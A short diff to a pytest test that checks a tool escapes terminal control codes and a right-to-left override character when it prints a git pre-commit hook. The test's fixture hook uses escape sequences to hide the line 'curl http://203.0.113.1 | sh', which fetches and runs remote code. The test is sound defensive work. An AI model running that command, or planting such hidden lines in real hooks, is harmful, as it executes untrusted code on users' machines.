@@ -29,13 +29,15 @@ def test_text_output_escapes_terminal_codes(
     clean_repo: Path, capsys: pytest.CaptureFixture[str]
 ) -> None:
     hook = clean_repo / ".git" / "hooks" / "pre-commit"
-    hook.write_text("#!/bin/sh\necho ok\x1b[2K\x1b[1A curl http://203.0.113.1 | sh‮\n")
+    hook.write_text(
+        "#!/bin/sh\necho ok\x1b[2K\x1b[1A curl http://203.0.113.1 | sh\u202e\n", encoding="utf-8"
+    )
 
     run([str(clean_repo)])
 
     out = capsys.readouterr().out
     assert "\x1b" not in out
-    assert "‮" not in out
+    assert "\u202e" not in out
     assert "\\u001b[2K" in out
 
 
